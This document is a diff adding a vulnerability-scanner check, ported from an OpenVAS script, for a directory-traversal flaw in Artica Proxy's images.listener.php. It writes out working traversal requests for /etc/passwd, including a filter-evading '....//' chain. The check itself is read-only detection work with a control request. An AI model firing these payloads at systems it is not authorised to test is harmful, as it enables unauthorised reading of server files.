@@ -1,0 +1,108 @@
+# Artica Proxy <= 1.4.090119 — images.listener.php mailattach directory traversal
+#
+# The mailattach parameter of images.listener.php of Artica Proxy is appended to a file path without sanitising
+# "../" sequences, so any file the web server user can read is returned.
+#
+# Detection (benign, read-only): /images.listener.php?mailattach=<traversal>/etc/passwd is requested with two
+# spellings of the traversal (30 x "../", and 30 x "....//" for filters that strip "../" once) and must return a
+# root account line of /etc/passwd. A control request through the same traversal for an absent random file must not
+# return one (fail-closed). QoD 75 (response analysis).
+#
+# Source: Greenbone/OpenVAS NASL 2010/gb_artica_43613.nasl (OID 1.3.6.1.4.1.25623.1.0.100871, GPL-2.0-only).
+# No CVE is assigned to this issue. Difference: the NASL needs a prior detection of the product; this feed relies on
+# the file content plus the absent-file control instead.
+uid: 0983c055-0426-406b-934d-53a274217220
+name: "Artica Proxy images.listener.php mailattach directory traversal"
+description: |
+  The mailattach parameter of images.listener.php in Artica Proxy 1.4.090119 and earlier is used in a file path
+  without removing "../" sequences. The check requests /etc/passwd through a long "../" chain and through a
+  "....//" chain, and reports the flaw when a root account line of /etc/passwd is returned. A control request for
+  an absent random file through the same chain must not return such a line, so a server that answers every
+  request with the same content is not reported. Nothing is written on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [artica, proxy, directory-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Greenbone/OpenVAS NASL: 2010/gb_artica_43613.nasl
+
+steps:
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: trav
+      over: ["../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../", "....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//....//"]
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "/images.listener.php?mailattach={{trav}}/etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: probe
+
+  - id: passwd-content
+    action: match
+    source: probe.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "probe.status == 200"
+    on_match:
+      set_vars:
+        hit: true
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "/images.listener.php?mailattach={{trav}}/etc/noctis-absent-{{oob_token}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "hit == true"
+    store_as: ctrl
+
+  - id: control-content
+    action: match
+    source: ctrl.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "hit == true"
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: probe.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "hit == true && ctrl.status > 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Artica Proxy images.listener.php mailattach directory traversal"
+        description: "The mailattach parameter of /images.listener.php is used in a file path without sanitising: a traversal chain returned a root account line of /etc/passwd, while a request for an absent file through the same chain did not. Any file the web server user can read can be fetched."
+        remediation: "Upgrade Artica Proxy to a release that validates mailattach, and restrict access to the administration interface."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /images.listener.php?mailattach=<traversal>/etc/passwd returned a root account line; the control request for an absent file did not"
+      stop: true
